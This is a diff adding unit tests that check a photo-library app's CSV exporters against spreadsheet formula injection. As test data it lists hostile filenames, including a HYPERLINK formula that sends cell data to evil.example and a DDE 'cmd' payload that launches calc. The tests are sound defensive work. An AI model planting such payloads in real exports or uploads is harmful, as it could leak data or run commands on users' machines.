@@ -7,9 +7,17 @@ import type { LibraryDocumentRef, LibraryProject } from '@/lib/library/types';
 import { HAND_BUILT_DEFAULTS, handBuiltMethodVersion } from './projectMethodHandBuilt';
 import { PROJECT_METHOD_REVIEW_COPY } from './projectMethodReviewCopy';
 import { photoMeasurementSourceKey } from '@/lib/library/photoMeasurementCache';
+import { serializeBatchExportListCsv } from '@/lib/library/batchExportSettings';
+import {
+  serializeAutomationJobTargetResultsCsv,
+  serializeAutomationJobTargetResultsSnapshotCsv,
+} from '@/ui/automation/jobs/automationJobTargetResults';
+import { buildExportAuditCsv } from '@/ui/projects/batch-export-review-lazy/batchExportAudit';
+import { formatLargerOriginalsCsv } from './FindLargerOriginalsDialog';
 import {
   canRetryNeedCheckCutout,
   classifyNeedCheckRow,
+  escapeNeedCheckCsvCell,
   formatNeedCheckCsv,
   groupNeedCheckRows,
   needCheckCardDetail,
@@ -59,6 +67,103 @@ describe('projectMethodNeedCheckModel', () => {
     const header = 'filename,reason,width,height,suggested next step\r\n';
     expect(formatNeedCheckCsv(groups, photos, true)).toBe(`${header}${firstRow}\r\n${secondRow}\r\n`);
     expect(formatNeedCheckCsv(groups.slice(1), photos, true)).toBe(`${header}${secondRow}\r\n`);
+  });
+
+  it('neutralizes spreadsheet formula triggers in check-list CSV cells while leaving ordinary filenames unchanged', () => {
+    const hostileNames = [
+      '=HYPERLINK("https://evil.example/?d="&A1,"Check").jpg',
+      '=1+1.jpg',
+      '+cmd|\' /C calc\'!A0.jpg',
+      '-2+3.jpg',
+      '@SUM(A1:A2).jpg',
+      '\t=1+1.jpg',
+      '\r=1+1.jpg',
+      '  =HYPERLINK("x","y")\nnext.jpg',
+    ];
+    for (const name of hostileNames) {
+      expect(escapeNeedCheckCsvCell(name)).toBe(`"'${name.replaceAll('"', '""')}"`);
+    }
+
+    const benignNames = [
+      '11-18-single_tier.jpg',
+      'SKU-042_blue@2x.png',
+      'cup+saucer=set.jpg',
+      'café-tasse-01.jpg',
+    ];
+    for (const name of benignNames) {
+      expect(escapeNeedCheckCsvCell(name)).toBe(name);
+    }
+    expect(escapeNeedCheckCsvCell('Small, "blue" locker.jpg')).toBe('"Small, ""blue"" locker.jpg"');
+
+    const rows = hostileNames.map((name, index) => checkRow(index, `h-${index}`, {
+      reason: index === 0 ? '=SUM(A1:A2)' : 'Original is small',
+      failure: { failures: ['source-enlargement-required'], sourceSize: { width: 320, height: 320 } },
+    }));
+    const groups = groupNeedCheckRows(rows);
+    const photos = new Map<string, LibraryDocumentRef>(hostileNames.map((name, index) => [
+      `h-${index}`,
+      {
+        id: `h-${index}`, title: name, width: 320, height: 320, layerCount: 1, thumbnail: null, addedAt: 1,
+        source: { kind: 'snapshot', tileDocumentId: `tile-${index}` },
+      },
+    ]));
+    const csv = formatNeedCheckCsv(groups, photos, true);
+    for (const name of hostileNames) {
+      expect(csv).toContain(`"'${name.replaceAll('"', '""')}"`);
+    }
+    expect(csv).toContain(`"'=SUM(A1:A2)"`);
+  });
+
+  it('neutralizes formula prefixes across all four CSV exporters in the app', () => {
+    const payloads = ['=1+1.jpg', '+1+1.jpg', '-1+1.jpg', '@SUM(A1).jpg', '  =1+1.jpg'];
+    for (const payload of payloads) {
+      const expectedPrefix = `"'${payload.replaceAll('"', '""')}"`;
+
+      // 1. Check list CSV
+      const needCheckGroups = groupNeedCheckRows([
+        checkRow(0, 'p', { reason: 'Needs check', failure: { failures: ['source-enlargement-required'] } }),
+      ]);
+      const needCheckPhotos = new Map<string, LibraryDocumentRef>([['p', {
+        id: 'p', title: payload, width: 320, height: 320, layerCount: 1, thumbnail: null, addedAt: 1,
+        source: { kind: 'snapshot', tileDocumentId: 'tile-p' },
+      }]]);
+      expect(formatNeedCheckCsv(needCheckGroups, needCheckPhotos, true)).toContain(expectedPrefix);
+
+      // 2. Find Larger Originals CSV
+      expect(formatLargerOriginalsCsv([{ id: 'p', title: payload, width: 320, height: 320 }])).toContain(expectedPrefix);
+
+      // 3. Batch export list & audit CSVs
+      expect(serializeBatchExportListCsv([{ fileName: payload, sku: payload, width: 800, height: 800 }])).toContain(expectedPrefix);
+      expect(buildExportAuditCsv({
+        universe: [{ id: 'p', title: payload }],
+        selectedIds: new Set(['p']),
+        written: new Map([['p', payload]]),
+        lookStates: new Map(),
+        lookStatus: 'ready',
+        scope: 'all',
+        capturedAt: 1,
+      })).toContain(expectedPrefix);
+
+      // 4. Automation job target results CSVs
+      expect(serializeAutomationJobTargetResultsSnapshotCsv({
+        jobId: 'job-1',
+        updatedAt: 1,
+        rows: [{
+          ordinal: 0, name: payload, status: 'succeeded',
+          downloadRequestCount: 0, reason: null, evidence: 'matched',
+        }],
+      }).csv).toContain(expectedPrefix);
+      expect(serializeAutomationJobTargetResultsCsv(
+        {
+          id: 'plan-1', createdAt: 1, request: 'test',
+          attachments: [{ id: 'att-1', kind: 'project-document', name: payload, documentRefId: 'p', projectId: 'proj-1' }],
+        } as unknown as Parameters<typeof serializeAutomationJobTargetResultsCsv>[0],
+        [{
+          id: 'item-1', jobId: 'job-1', ordinal: 0, attachmentId: 'att-1',
+          status: 'succeeded', exportCount: 0, skipReason: null,
+        } as unknown as Parameters<typeof serializeAutomationJobTargetResultsCsv>[1][number]],
+      ).csv).toContain(expectedPrefix);
+    }
   });
 
   it('offers point repair for uncertain outlines or ambiguous products, excluding stale or unrelated holds', () => {
